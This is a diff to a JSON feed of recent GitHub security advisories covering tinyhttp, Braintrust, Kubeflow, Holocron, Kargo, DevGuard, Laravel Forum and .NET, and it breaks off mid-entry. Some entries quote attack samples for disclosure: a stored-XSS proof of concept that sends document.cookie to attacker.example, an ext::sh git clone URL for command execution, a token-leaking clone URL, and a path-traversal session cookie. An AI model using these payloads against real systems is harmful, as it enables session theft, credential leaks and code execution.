@@ -1,12 +1,273 @@
 {
   "feed": "github-advisories",
   "source": "https://api.github.com/advisories?type=reviewed&per_page=100&sort=published&direction=desc",
-  "fetched_at": "2026-12-10T21:15:27+00:00",
+  "fetched_at": "2026-12-11T12:22:36+00:00",
   "window_days": 3,
-  "window_start": "2026-12-08",
-  "window_end": "2026-12-10",
+  "window_start": "2026-12-09",
+  "window_end": "2026-12-11",
   "count": 100,
   "items": [
+    {
+      "cve": "CVE-2026-85989",
+      "ghsa": "GHSA-8q4p-mhxr-fq83",
+      "title": "tinyhttp: Open Redirect via Backslash Preservation in @tinyhttp/res",
+      "description": "### Summary\n_A vulnerability exists in the `@tinyhttp/res` package where the `setLocationHeader` function fails to properly encode or reject backslash (`\\`) characters in the authority portion of a URL. This can lead to an Open Redirect when user-controlled input is passed to `res.redirect()` or `res.location()`._\n\nThis behavior is a discrepancy from Express.js v5, which mitigates this by using the `encodeurl` library to properly encode dangerous characters in the entire URL. Tinyhttp's custom implementation in `packages/res/src/headers.ts` explicitly allows backslashes in the regex match and only encodes the path portion, leaving the authority vulnerable.\n\n### Details\nAffected file(s): `packages/res/src/header.ts`\nFunction: `setLocationHeader`\nLine: 36 - 51\nRegex: schemeAndHostRegExp\n\nSnippet:\n```\nconst charsetRegExp = /;\\s*charset\\s*=/\nconst schemeAndHostRegExp = /^(?:[a-zA-Z][a-zA-Z0-",
+      "severity": "medium",
+      "published": "2026-12-11T00:38:47+00:00",
+      "link": "https://github.com/advisories/GHSA-8q4p-mhxr-fq83"
+    },
+    {
+      "cve": "CVE-2026-85722",
+      "ghsa": "GHSA-6j45-w2wp-gg6g",
+      "title": "tinyhttp: Path Traversal in `res.sendFile()` and `res.download()` when `root` option is not specified.",
+      "description": "### Summary\n`res.sendFile()` and `res.download()` in `@tinyhttp/send` v2.2.5 fail to check for directory traversal sequences (`../`) when the `root` option is omitted. This allows an attacker to read **any file on the server filesystem** accessible to the Node.js process (including `/etc/passwd`).\n\n### Details\nVulnerable part of the code:\nfile: `@tinyhttp/send/dist/sendFile.js` (lines 30–37)\n```js\nconst filePath = root\n    ? (() => {\n        const normalizedPath = normalize(`.${sep}${path}`);\n        if (UP_PATH_REGEXP.test(normalizedPath))\n            throw new TypeError('path must not contain \"..\"');\n        return join(root, normalizedPath);\n      })()\n    : path;   // ← NO CHECK when root is undefined\n```\n\nSecurity check with error `TypeError('path must not contain \"..\"');`  is only performed if root is specified. If it is not specified, path traversal is possible.\n\n#### Citation fro",
+      "severity": "medium",
+      "published": "2026-12-11T00:37:22+00:00",
+      "link": "https://github.com/advisories/GHSA-6j45-w2wp-gg6g"
+    },
+    {
+      "cve": "CVE-2026-85276",
+      "ghsa": "GHSA-xwg7-7579-vg67",
+      "title": "Braintrust: LiteLLM instrumentation may record provider credentials in Braintrust trace metadata",
+      "description": "### Impact\n\nAn implementation bug in Braintrust-maintained LiteLLM instrumentation caused most keyword arguments passed directly to instrumented LiteLLM calls to be included in Braintrust span metadata.\n\nThis could include provider credentials and cloud secrets such as:\n\n- `api_key`\n- authorization and API-key headers\n- Azure authentication tokens\n- AWS access keys, secret keys, and session tokens\n- Google Vertex AI credentials\n- other provider-specific credential arguments\n\nThis was not the result of a supply chain attack or a compromise of the `braintrust` PyPI package, build, publishing process, LiteLLM, or Braintrust systems.\n\nWhen affected traces were sent to Braintrust, these values were transmitted and stored in customer traces. Users with access to the affected Braintrust project and traces may have been able to view them.\n\nThe affected behavior was present when `wrap_litellm()` ",
+      "severity": "high",
+      "published": "2026-12-11T00:36:09+00:00",
+      "link": "https://github.com/advisories/GHSA-xwg7-7579-vg67"
+    },
+    {
+      "cve": "CVE-2026-85273",
+      "ghsa": "GHSA-h8xp-g5cq-35xw",
+      "title": "Braintrust: Claude Agent SDK instrumentation may record API keys in Braintrust trace metadata",
+      "description": "### Impact\n\nAn implementation bug in Braintrust-maintained Claude Agent SDK instrumentation caused API keys passed directly through `query({ options: { apiKey } })` to be included in Braintrust span metadata. This was not the result of a supply chain attack or a compromise of the npm package, build, or publishing process.\n\nThe affected API keys were transmitted to Braintrust and stored in customer traces, where users with access to the affected project may have been able to view them.\n\nThe affected behavior was present when `wrapClaudeAgentSDK()` was first released in `braintrust` version `0.4.0` on October 2, 2025 to npm.\n\nA deployment is affected when all of the following are true:\n\n1. It uses the `braintrust` JavaScript SDK within: `>=0.4.0, <3.23.1`.\n2. It instruments the Anthropic Claude Agent SDK through either:\n   - `wrapClaudeAgentSDK()`, available beginning in `braintrust@0.4.0`",
+      "severity": "high",
+      "published": "2026-12-11T00:35:49+00:00",
+      "link": "https://github.com/advisories/GHSA-h8xp-g5cq-35xw"
+    },
+    {
+      "cve": "CVE-2026-63631",
+      "ghsa": "GHSA-r7g8-78wq-m666",
+      "title": "Kubeflow Model Registry allows cross-tenant access through an overly broad Istio authorization policy",
+      "description": "## Summary\n\nThe Kubeflow Model Registry core REST server performs no authentication or authorization of its own. It never reads the caller identity; the only Authorization reference anywhere in the server is a CORS allowlist. Tenancy is meant to be enforced by deploying one Model Registry per profile namespace and by the Istio AuthorizationPolicy shipped in options/istio. That policy contains a rule that allows any request carrying a non-empty Authorization header as long as it does not also carry a kubeflow-userid header, with no constraint on the caller principal or source namespace, and the project ships no RequestAuthentication to validate the token. Because Istio ALLOW policies are additive, this rule widens access past the per-namespace owner-only baseline: any pod in any namespace can present its own ServiceAccount token, omit the kubeflow-userid header, and reach another tenant's",
+      "severity": "critical",
+      "published": "2026-12-11T00:34:16+00:00",
+      "link": "https://github.com/advisories/GHSA-r7g8-78wq-m666"
+    },
+    {
+      "cve": "CVE-2026-63185",
+      "ghsa": "GHSA-f5rx-pv38-28f9",
+      "title": "Bracex: Denial of Service via Exponential-Time Backtracking on Unbalanced Braces",
+      "description": "### Summary\n\n`bracex` expands a brace pattern such as `a{1,2}b` into a list of strings (`['a1b', 'a2b']`). The library provides a `limit` option (default `1000`) that controls expansion, including the documented ability to disable it with `limit=0`.\n\nWhen the parser encounters a `{` that does not form a valid group, it rewinds and re-parses the remainder of the string from the next character. Each additional unmatched `{` doubles the work, so an input that is small relative to common request-size limits causes `bracex.expand` and `bracex.iexpand` to consume CPU time without bound (triggered by inputs of approximately 24 bytes).\n\nThe `limit` value does not prevent this behavior: the output is a single string, so the counter is not incremented during the failing re-parses, and no `limit` value (including `0`) constrains them.\n\nAll released versions up to and including 2.6 are affected. The",
+      "severity": "high",
+      "published": "2026-12-11T00:33:22+00:00",
+      "link": "https://github.com/advisories/GHSA-f5rx-pv38-28f9"
+    },
+    {
+      "cve": "CVE-2026-82400",
+      "ghsa": "GHSA-m735-6r63-9h7q",
+      "title": "OpenA2A AIM: Delegation verification does not enforce the signed expiry window (expired delegations verify as valid)",
+      "description": "### Impact\n\n`verifyDelegation` and `verifyDelegationChain` in `@opena2a/aim-sdk` verified a delegation's Ed25519 signature, delegator-to-key identity binding, and scope narrowing, but never evaluated the delegation's signed `expiresAt` / `createdAt` window. As a result an **expired delegation still verified as valid**, and in a chain a **child delegation could remain valid after its parent had expired**.\n\nApplications relying on delegation verification to authorize agent-to-agent actions treated time-bounded authority as if it never expired. An actor holding a previously-legitimate but now-expired delegation could continue to pass verification indefinitely, and a sub-delegator could issue a child whose lifetime exceeded its parent's. `expiresAt` is part of the signed payload, so it cannot be forged — the flaw is solely that verification did not read it (a missing enforcement step, not a ",
+      "severity": "high",
+      "published": "2026-12-11T00:32:17+00:00",
+      "link": "https://github.com/advisories/GHSA-m735-6r63-9h7q"
+    },
+    {
+      "cve": "CVE-2026-81512",
+      "ghsa": "GHSA-82ww-mx23-fmq6",
+      "title": "Holocron: Remote code execution via git ext:: transport in a crafted webhook clone URL (holocron-sync --webhook)",
+      "description": "## Impact\n\nThe webhook listener passes the push event's repository.clone_url unsanitized into git clone (sync_one_repo → _ensure_local_mirror in src/holocron/mirror.py). Because the value is not restricted to an http(s) URL, a clone_url using git's ext:: transport — e.g. ext::sh -c \"id\" — causes git to execute an arbitrary command on the host. In affected versions the Docker image also runs as root, so this is code execution as root inside the container. (A leading - in the value additionally allows git argument injection.)\n\n## Patches\n\nFixed in 1.4.1: clone_url must use an http(s) scheme, enforced at the single sync chokepoint (is_safe_clone_url in sync_one_repo), rejecting ext::, file://, ssh://, and option-like values. The container also now runs as a non-root user.",
+      "severity": "medium",
+      "published": "2026-12-11T00:31:35+00:00",
+      "link": "https://github.com/advisories/GHSA-82ww-mx23-fmq6"
+    },
+    {
+      "cve": "CVE-2026-81514",
+      "ghsa": "GHSA-fcw5-h6vw-hqqh",
+      "title": "Holocron: GitHub token exfiltration via a crafted webhook clone URL host (holocron-sync --webhook)",
+      "description": "## Impact\nGitHubProvider.get_remote_url (src/holocron/providers/github.py) injects the configured GitHub OAuth token into the clone URL's host without verifying the host. A crafted clone_url such as https://attacker.example/x.git causes Holocron to send oauth2:<GITHUB_TOKEN>@attacker.example, disclosing the token (commonly a repo-scoped PAT with full read/write to the victim's private repositories) to an attacker-controlled server.\n\n## Patches\nFixed in 1.4.1: the token is pinned to the GitHub host derived from the configured API URL (api.github.com/GHE host). If the clone URL points anywhere else, the sync is refused and no credential is attached.\n\n## Workarounds\n(shared — see above). Additionally, rotate GITHUB_TOKEN if you suspect exposure, and scope it minimally.",
+      "severity": "medium",
+      "published": "2026-12-11T00:31:16+00:00",
+      "link": "https://github.com/advisories/GHSA-fcw5-h6vw-hqqh"
+    },
+    {
+      "cve": "CVE-2026-81513",
+      "ghsa": "GHSA-wwxm-35r5-c6vw",
+      "title": "Holocron: Path traversal / arbitrary file write via a crafted webhook repository name (holocron-sync --webhook)",
+      "description": "## Impact\nrepository.name is used as a filesystem path component (os.path.join(storage, f\"{name}.git\") in src/holocron/mirror.py) with no validation. A crafted name containing ../ or an absolute path escapes the configured storage directory, causing git to write a mirror (and optional sidecar checkout of attacker-controlled repository content) to an attacker-chosen location. Writing controlled files to a sensitive path (e.g. a cron directory, a startup script, a served web root) can be escalated to code execution.\n\n## Patches\nFixed in 1.4.1: repository.name is confined to a strict slug (is_safe_repo_name — no path separators, no ./.. traversal) at the sync chokepoint, covering both the webhook and polling paths.",
+      "severity": "medium",
+      "published": "2026-12-11T00:30:57+00:00",
+      "link": "https://github.com/advisories/GHSA-wwxm-35r5-c6vw"
+    },
+    {
+      "cve": "CVE-2026-62981",
+      "ghsa": "GHSA-q3p5-v4g2-85hm",
+      "title": "Bracex: Denial of Service via Omission of Empty Comma-Slot Counting",
+      "description": "### Summary\n\n`bracex` expands a brace pattern such as `a{1,2}b` into a list of strings (`['a1b', 'a2b']`). The library provides a `limit` option (default `1000`) that controls expansion, including the documented ability to disable it with `limit=0`.\n\nAn empty slot in a group (produced by `,,`, a leading `,`, or a trailing `,`) is added to the output without incrementing the counter. Inputs that are small relative to common request-size limits can therefore cause `bracex.expand` and `bracex.iexpand` to have the following effects:\n\n- Return more results than `limit` permits, with unbounded memory use,\n- Terminate the Python process with a segmentation fault that cannot be caught by exception handling.\n\nThe `limit` value does not prevent either behavior. Because empty slots are uncounted, the crash occurs at any `limit`, including the default and `limit=1`. An application that sets a strict",
+      "severity": "high",
+      "published": "2026-12-11T00:29:07+00:00",
+      "link": "https://github.com/advisories/GHSA-q3p5-v4g2-85hm"
+    },
+    {
+      "cve": "CVE-2026-62980",
+      "ghsa": "GHSA-88pj-cgpg-492r",
+      "title": "Bracex: Denial of Service via Uncontrolled Recursion When Gathering Literals",
+      "description": "### Summary\n\n`bracex` expands a brace pattern such as `a{1,2}b` into a list of strings (`['a1b', 'a2b']`). The library provides a `limit` option (default `1000`) that controls expansion, including the documented ability to disable it with `limit=0`.\n\nThe library gathers a run of literal characters by wrapping the partial result in a new generator for each character. A string that contains no braces, small relative to common request-size limits, causes `bracex.expand` and `bracex.iexpand` to have the following effects:\n\n- Raise `RecursionError` on input containing no braces, once the input length approaches the recursion limit (default ~1000),\n- Terminate the Python process with a segmentation fault that cannot be caught by exception handling if the application has raised its recursion limit.\n\nThe `limit` value does not prevent either behavior: the input contains no braces, commas, or ran",
+      "severity": "high",
+      "published": "2026-12-11T00:28:31+00:00",
+      "link": "https://github.com/advisories/GHSA-88pj-cgpg-492r"
+    },
+    {
+      "cve": "CVE-2026-77402",
+      "ghsa": "GHSA-c84m-p8px-4wpx",
+      "title": "Spiral Framework: Session id path traversal in spiral/session leading to arbitrary file write",
+      "description": "## Impact\n\nThe HTTP session component takes the session id straight from the client-supplied `sid` cookie. The id validator `Session::validID()` was inert because it compared the result of `preg_match()` with `!== false`: `preg_match()` returns `1` on match, `0` on no match and `false` only on an engine error, so the allowlist accepted **every** string, including one containing path separators and `..` segments.\n\nThe default file-based session handler (`FileHandler`) then built the on-disk path by concatenating that attacker-controlled id onto the session directory with no containment (`getFilename()` used neither `basename()` nor `realpath()`). An unauthenticated request carrying `Cookie: sid=../../some/path` therefore caused the serialized session to be written — and any missing parent directories to be created — at an arbitrary location outside the configured `runtime/session` directo",
+      "severity": "critical",
+      "published": "2026-12-11T00:27:41+00:00",
+      "link": "https://github.com/advisories/GHSA-c84m-p8px-4wpx"
+    },
+    {
+      "cve": "CVE-2026-81191",
+      "ghsa": "GHSA-mq5m-fmj8-28hr",
+      "title": "Micronaut gRPC JSON proxy aggregates unbounded server-streaming responses into memory",
+      "description": "### Summary\nThe JSON-to-gRPC proxy in `protobuff-json-support` can aggregate an unbounded server-streaming response in memory. A request to an exposed streaming method is collected into a `List<Message>`, then converted into a second list of JSON strings and one joined JSON array before the HTTP response is returned. An attacker who can reach the proxy and invoke a method that emits many or large messages can drive the serving JVM into heap exhaustion.\n\n### Details\n`GrpcProxyController` registers the JSON proxy under the configurable `grpc-json` path and exposes `@Post(\"/{serviceName}/{methodName}\")`, accepting caller-controlled service and method names plus a JSON request body at `protobuff-json-support/src/main/java/io/micronaut/protobuf/json/GrpcProxyController.java:56` and `protobuff-json-support/src/main/java/io/micronaut/protobuf/json/GrpcProxyController.java:67`. The controller fo",
+      "severity": "high",
+      "published": "2026-12-11T00:26:08+00:00",
+      "link": "https://github.com/advisories/GHSA-mq5m-fmj8-28hr"
+    },
+    {
+      "cve": "CVE-2026-77624",
+      "ghsa": "GHSA-xx8h-gw9m-m95p",
+      "title": "Kargo: Privilege escalation via Generic Resource Creation API Endpoints",
+      "description": "## Summary\n\nGHSA-wp4p-hr79-q4g8 fixed a privilege-escalation flaw in Kargo's project-scoped RBAC API by adding a per-request check that verifies a requester already holds every permission they confer. That check lives in Kargo's dedicated Role-management layer. It is **not** reached by Kargo's generic resource endpoints -- `POST`/`PUT /v1beta1/resources` (backing `kargo create -f` and `kargo apply -f`) and their legacy gRPC equivalents -- which create and update raw Kubernetes RBAC resources directly.\n\nThe generic endpoints authorize only the coarse standard verb (`create`/`update` on the resource _kind_) via the authorizing client, then perform the write with the Kargo API server's own, broadly-privileged credentials. This is the same condition GHSA-wp4p-hr79-q4g8 describes: the write is not performed as the requester, so Kubernetes' native escalation prevention (which evaluates the wri",
+      "severity": "critical",
+      "published": "2026-12-11T00:25:37+00:00",
+      "link": "https://github.com/advisories/GHSA-xx8h-gw9m-m95p"
+    },
+    {
+      "cve": "CVE-2026-77623",
+      "ghsa": "GHSA-f72x-6fm6-94rq",
+      "title": "Kargo: Missing Authorization Vulnerability in Generic Resource Creation API Endpoints",
+      "description": "## Summary\n\nKargo's authorization model includes a `promote` verb -- a non-standard Kubernetes [\"dolphin verb\"](https://www.aquasec.com/blog/kubernetes-verbs/) -- that controls which `Stage`s a user may promote `Freight` to. It exists to grant promotion access on a per-`Stage` basis: standard `create` permission on `Promotion` resources is namespace- (Project-) wide, so the `promote` verb is what distinguishes, for example, a user who may promote to `test` from one who may also promote to `prod`.\n\nGHSA-5vvm-67pj-72g4 corrected three REST API endpoints that omitted this check. The generic resource creation endpoints -- which accept arbitrary resource manifests and back `kargo create -f` and `kargo apply -f` -- were not in scope of that advisory and remain affected:\n\n1. `POST /v1beta1/resources`\n2. `PUT /v1beta1/resources` (upsert)\n\nBoth endpoints, and their legacy gRPC counterparts, enfor",
+      "severity": "medium",
+      "published": "2026-12-11T00:24:54+00:00",
+      "link": "https://github.com/advisories/GHSA-f72x-6fm6-94rq"
+    },
+    {
+      "cve": "CVE-2026-62678",
+      "ghsa": "GHSA-33x2-jv8j-4cxv",
+      "title": "Kanban: Command Execution via `runCommand` API is possible through DNS Rebinding",
+      "description": "### Summary\nThe `runCommand` tRPC endpoint executes arbitrary shell commands with `shell: true`. The server does not validate the `Host` header, making it vulnerable to DNS rebinding. Using DNS rebinding, a remote attacker with zero access can reach this endpoint. Requires tricking the user into visiting a URL. The root cause for this issue is the server exposes a shell execution endpoint on localhost with no authentication — any client that can reach the port can execute arbitrary commands. CORS is enabled which prevents CSRF, but its still possible to reach this endpoint via DNS rebinding since Origin header is not checked.\n\nAdd `Host` header validation as middleware applied to all incoming requests before routing. The rebinding attack depends on the browser using the attacker's domain as the `Host` header — rejecting anything other than `127.0.0.1` or `localhost` breaks the attack at ",
+      "severity": "high",
+      "published": "2026-12-11T00:24:15+00:00",
+      "link": "https://github.com/advisories/GHSA-33x2-jv8j-4cxv"
+    },
+    {
+      "cve": "CVE-2026-62359",
+      "ghsa": "GHSA-qfq7-8jgh-2272",
+      "title": "secon-tool: Sender Impersonation via Certificate Issuer Validation Gap",
+      "description": "### Impact\n\nCertificate‑issuer validation gap leading to sender impersonation.\n\nA Sender Impersonation flaw enables an enrolled participant (i.e. a legitimate user whose certificate is stored in the recipient’s directory) to forge a SECON message that the receiver authenticates as coming from any other participant. The root cause is an inadequate issuer‑validation step that accepts any directory entry as a signing authority, regardless of whether the certificate is a Certificate Authority (CA).\n\n#### Affected configurations\nAffected configurations populate the certificate directory with end-entity (participant) certificates. Deployments using an LDAP directory that holds only certificate-authority certificates are not affected through this path\n\n### Patches\nFixed versions: >= 1.2.3\n\nWhat the fix does\nIssuer lookup now rejects any certificate whose BasicConstraints value is not set (i.e. ",
+      "severity": "medium",
+      "published": "2026-12-11T00:23:57+00:00",
+      "link": "https://github.com/advisories/GHSA-qfq7-8jgh-2272"
+    },
+    {
+      "cve": "CVE-2026-62358",
+      "ghsa": "GHSA-2c7x-4vwq-c58v",
+      "title": "secon-tool: Signature Verification Bypass via Unsigned CMS Message",
+      "description": "### Impact\nA signature‑verification bypass accepts unsigned CMS messages as genuine.\n\nWho is impacted?\n– Any client that uses secon‑tool ≤ v1.2.1 to process inbound messages signed and encrypted using the GKV SECON security interface (Anlage 16)\n– Deployments that gate submission at the transport layer (enrolled-sender certificate) are less exposed; the library-level defect remains, but the unauthenticated-outsider path is closed at the transport gate.\n\nConsequence\n– An attacker who knows the recipient’s public encryption certificate can inject arbitrary, unauthenticated payloads. The recipient treats the payload as if it were signed by a trusted sender.\n\n### Patches\nFixed versions: >= 1.2.2\n\nWhat the fix does\n– _DefaultSubscriber_ now validates that the _SignerInfo_ collection is non‑empty and throws an exception when it is not. This restores the mandatory “at least one signer” requirem",
+      "severity": "high",
+      "published": "2026-12-11T00:22:27+00:00",
+      "link": "https://github.com/advisories/GHSA-2c7x-4vwq-c58v"
+    },
+    {
+      "cve": "CVE-2026-77562",
+      "ghsa": "GHSA-2r59-v6hw-47v8",
+      "title": "DevGuard: Cross-tenant write to vulnerability events: missing object-level authorization on dependency-vuln event creation",
+      "description": "### Impact\n\nThe endpoint that creates vulnerability events (status changes and comments) does not\nverify that the targeted vulnerability belongs to the asset in the request path, and the\nroute is missing the object-level role check that all comparable mutating routes enforce.\n\n```\nPOST /organizations/{org}/projects/{project}/assets/{asset}/refs/{ref}/dependency-vulns/{dependencyVulnID}\n```\n\n\nRoot causes:\n\n1. **The vulnerability is loaded by primary key only.** `CreateEvent`\n   (controllers/dependency_vuln_controller.go:380-410) resolves the vulnerability with\n   `dependencyVulnRepository.Read(ctx, nil, dependencyVulnID)`. That repository method\n   (database/repositories/dependency_vuln_repository.go:240-247) executes\n   `First(&t, \"id = ?\", id)` with **no constraint on the asset / asset version** from the\n   path. The path `asset.ID` is forwarded to the event service but is never used to",
+      "severity": "medium",
+      "published": "2026-12-11T00:21:15+00:00",
+      "link": "https://github.com/advisories/GHSA-2r59-v6hw-47v8"
+    },
+    {
+      "cve": "CVE-2026-63480",
+      "ghsa": "GHSA-55x7-cxhh-m8j3",
+      "title": "DevGuard: Path traversal in in-toto supply-chain link upload allows authenticated project members to write arbitrary files on the DevGuard server",
+      "description": "### Summary\n \nThe in-toto supply-chain attestation endpoint accepts a free-form `filename` field that is stored verbatim and later used to write files to disk without sanitization, enabling any authenticated project member to write attacker-controlled bytes to an arbitrary path writable by the DevGuard process.\n \n**Endpoint:**\n````\nPOST /api/v1/organizations/{org}/projects/{project}/assets/{asset}/in-toto/\n````\n \n### Root cause\n \nThe request DTO (`dtos.CreateInTotoLinkRequest`) includes a `filename` string that the controller (`controllers/intoto_controller.go`, `Create`) stores verbatim into `models.InTotoLink.Filename` with no sanitization. The in-toto signature verification (`metadata.VerifySignature`) covers only the `payload`, not `filename`, so the filename is fully attacker-controlled after upload.\n \nWhen the supply chain is verified (`services/intoto_service.go`, `VerifySupplyCha",
+      "severity": "high",
+      "published": "2026-12-11T00:20:38+00:00",
+      "link": "https://github.com/advisories/GHSA-55x7-cxhh-m8j3"
+    },
+    {
+      "cve": "CVE-2026-77515",
+      "ghsa": "GHSA-xwh8-95w6-jjqc",
+      "title": "Laravel Forum: Stored XSS in Pending Approval queue (blade-tailwind preset)",
+      "description": "Summary\n-------\nContent submitted to a moderated category is stored without\nsanitization and later displayed without escaping in the moderator's\nPending Approval review queue. Every other view in the package escapes\npost content via a Forum::render() helper - these two views don't.\n\nAffected files\n--------------\n- ui-presets/blade-tailwind/views/post/pending-approval.blade.php:33\n    {!! $post->content !!}\n- ui-presets/blade-tailwind/views/thread/pending-approval.blade.php:42\n    {!! $thread->firstPost->content !!}\n\nImpact\n------\nA regular user who posts to a moderated category can inject\nJavaScript that runs in a moderator's browser as soon as they open\nthe queue to review it.\n\nPoC\n---\n1. Post to a category with requiresPostApproval() enabled, content:\n       <script>fetch('https://attacker.example/steal?c='+document.cookie)</script>\n2. As a moderator, visit /pending-approval/posts (or ",
+      "severity": "medium",
+      "published": "2026-12-11T00:20:24+00:00",
+      "link": "https://github.com/advisories/GHSA-xwh8-95w6-jjqc"
+    },
+    {
+      "cve": "CVE-2026-136570",
+      "ghsa": "GHSA-mr7c-36pq-2g89",
+      "title": "Microsoft Security Advisory CVE-2026-136570 - .NET Denial of Service Vulnerability",
+      "description": "## Executive summary\n\nMicrosoft is releasing this security advisory to provide information about a vulnerability in .NET. This advisory provides guidance on updating affected applications and components.\n\nUnbounded caching of JSON property names in System.Text.Json can exhaust memory and cause a denial of service.\n\n## Announcement\n\nAnnouncement for this issue can be found at https://github.com/dotnet/announcements/issues/537\n\n## CVSS Details\n\n- **Version:** 3.1\n- **Severity:** High\n- **Score:** 7.5 (base score)\n- **Vector:** `CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H/E:U/RL:O/RC:C`\n- **Weakness:** CWE-770 (Allocation of Resources Without Limits or Throttling)\n\n## Affected Platforms\n\n- **Platforms:** Windows, Linux, macOS\n- **Architectures:** All\n\n## <a name=\"affected-packages\"></a>Affected Packages\n\nThe tables list affected version ranges and fixed package versions. Runtime and standa",
+      "severity": "high",
+      "published": "2026-12-11T00:19:08+00:00",
+      "link": "https://github.com/advisories/GHSA-mr7c-36pq-2g89"
+    },
+    {
+      "cve": "CVE-2026-133301",
+      "ghsa": "GHSA-jwwr-vjj5-fwh3",
+      "title": "Microsoft Security Advisory CVE-2026-133301 - .NET Security Feature Bypass Vulnerability",
+      "description": "## Executive summary\n\nMicrosoft is releasing this security advisory to provide information about a vulnerability in .NET. This advisory provides guidance on updating affected applications and components.\n\nIncorrect TLS channel-binding calculation on Linux can weaken authentication protections.\n\n## Announcement\n\nAnnouncement for this issue can be found at https://github.com/dotnet/announcements/issues/534\n\n## CVSS Details\n\n- **Version:** 3.1\n- **Severity:** Medium\n- **Score:** 5.9 (base score)\n- **Vector:** `CVSS:3.1/AV:N/AC:H/PR:N/UI:R/S:U/C:L/I:H/A:N/E:U/RL:O/RC:C`\n- **Weakness:** CWE-693 (Protection Mechanism Failure)\n\n## Affected Platforms\n\n- **Platforms:** Linux\n- **Architectures:** All\n\n## <a name=\"affected-packages\"></a>Affected Packages\n\nThe tables list affected version ranges and fixed package versions. Runtime and standalone deliveries are listed separately.\n\n### .NET 10.0 - aff",
+      "severity": "medium",
+      "published": "2026-12-11T00:17:32+00:00",
+      "link": "https://github.com/advisories/GHSA-jwwr-vjj5-fwh3"
+    },
+    {
+      "cve": "CVE-2026-133284",
+      "ghsa": "GHSA-qq45-j3hf-6c4j",
+      "title": "Microsoft Security Advisory CVE-2026-133284 - .NET Security Feature Bypass Vulnerability",
+      "description": "## Executive summary\n\nMicrosoft is releasing this security advisory to provide information about a vulnerability in .NET. This advisory provides guidance on updating affected applications and components.\n\nImproper OCSP response validation on Linux can allow TLS certificate authentication to be bypassed.\n\n## Announcement\n\nAnnouncement for this issue can be found at https://github.com/dotnet/announcements/issues/528\n\n## CVSS Details\n\n- **Version:** 3.1\n- **Severity:** High\n- **Score:** 7.4 (base score)\n- **Vector:** `CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:H/A:N/E:U/RL:O/RC:C`\n- **Weakness:** CWE-299 (Improper Check for Certificate Revocation)\n\n## Affected Platforms\n\n- **Platforms:** Linux\n- **Architectures:** All\n\n## <a name=\"affected-packages\"></a>Affected Packages\n\nThe tables list affected version ranges and fixed package versions. Runtime and standalone deliveries are listed separately.",
+      "severity": "high",
+      "published": "2026-12-11T00:16:22+00:00",
+      "link": "https://github.com/advisories/GHSA-qq45-j3hf-6c4j"
+    },
+    {
+      "cve": "CVE-2026-133290",
+      "ghsa": "GHSA-h75v-rcgg-854x",
+      "title": "Microsoft Security Advisory CVE-2026-133290 - ASP.NET Core Elevation of Privilege Vulnerability",
+      "description": "## Executive summary\n\nMicrosoft is releasing this security advisory to provide information about a vulnerability in ASP.NET Core. This advisory provides guidance on updating affected applications and components.\n\nOn Linux, Negotiate authentication can fail to bind LDAP security identifiers to the authenticated Kerberos principal, allowing an authenticated attacker to elevate privileges.\n\n## Announcement\n\nAnnouncement for this issue can be found at https://github.com/dotnet/announcements/issues/532\n\n## CVSS Details\n\n- **Version:** 3.1\n- **Severity:** High\n- **Score:** 7.5 (base score)\n- **Vector:** `CVSS:3.1/AV:N/AC:H/PR:L/UI:N/S:U/C:H/I:H/A:H/E:U/RL:O/RC:C`\n- **Weakness:** CWE-290 (Authentication Bypass by Spoofing)\n\n## Affected Platforms\n\n- **Platforms:** Linux\n- **Architectures:** All\n\n## <a name=\"affected-packages\"></a>Affected Packages\n\nThe tables list affected version ranges and fix",
+      "severity": "high",
+      "published": "2026-12-11T00:06:57+00:00",
+      "link": "https://github.com/advisories/GHSA-h75v-rcgg-854x"
+    },
+    {
+      "cve": "CVE-2026-133289",
+      "ghsa": "GHSA-fq9x-gv3c-8fxr",
+      "title": "Microsoft Security Advisory CVE-2026-133289 - ASP.NET Core Denial of Service Vulnerability",
+      "description": "## Executive summary\n\nMicrosoft is releasing this security advisory to provide information about a vulnerability in ASP.NET Core. This advisory provides guidance on updating affected applications and components.\n\nCostly Unicode normalization in ASP.NET Core Identity can be triggered with crafted input to consume excessive CPU and cause a denial of service.\n\n## Announcement\n\nAnnouncement for this issue can be found at https://github.com/dotnet/announcements/issues/550\n\n## CVSS Details\n\n- **Version:** 3.1\n- **Severity:** High\n- **Score:** 7.5 (base score)\n- **Vector:** `CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H/E:U/RL:O/RC:C`\n- **Weakness:** CWE-407 (Inefficient Algorithmic Complexity)\n\n## Affected Platforms\n\n- **Platforms:** Windows, Linux, macOS\n- **Architectures:** All\n\n## <a name=\"affected-packages\"></a>Affected Packages\n\nThe tables list affected version ranges and fixed package ver",
+      "severity": "high",
+      "published": "2026-12-10T23:34:16+00:00",
+      "link": "https://github.com/advisories/GHSA-fq9x-gv3c-8fxr"
+    },
+    {
+      "cve": "CVE-2026-133291",
+      "ghsa": "GHSA-cxwx-m655-xx65",
+      "title": "Microsoft Security Advisory CVE-2026-133291 - ASP.NET Core Denial of Service Vulnerability",
+      "description": "## Executive summary\n\nMicrosoft is releasing this security advisory to provide information about a vulnerability in ASP.NET Core. This advisory provides guidance on updating affected applications and components.\n\nMVC XML formatter registration can mishandle validation of System.Xml.Linq.XObject and System.Xml.XmlNode graphs, allowing crafted requests to consume excessive resources.\n\n## Announcement\n\nAnnouncement for this issue can be found at https://github.com/dotnet/announcements/issues/551\n\n## CVSS Details\n\n- **Version:** 3.1\n- **Severity:** Medium\n- **Score:** 5.3 (base score)\n- **Vector:** `CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:L/E:U/RL:O/RC:C`\n- **Weakness:** CWE-407 (Inefficient Algorithmic Complexity)\n\n## Affected Platforms\n\n- **Platforms:** Windows, Linux, macOS\n- **Architectures:** All\n\n## <a name=\"affected-packages\"></a>Affected Packages\n\nThe tables list affected version ",
+      "severity": "medium",
+      "published": "2026-12-10T23:31:30+00:00",
+      "link": "https://github.com/advisories/GHSA-cxwx-m655-xx65"
+    },
+    {
+      "cve": "CVE-2026-126835",
+      "ghsa": "GHSA-c5cf-gf4q-92vj",
+      "title": "MongoDB Node.js Driver: OIDC ENVIRONMENT confusion bypasses ALLOWED_HOSTS and leaks human-callback bearer tokens",
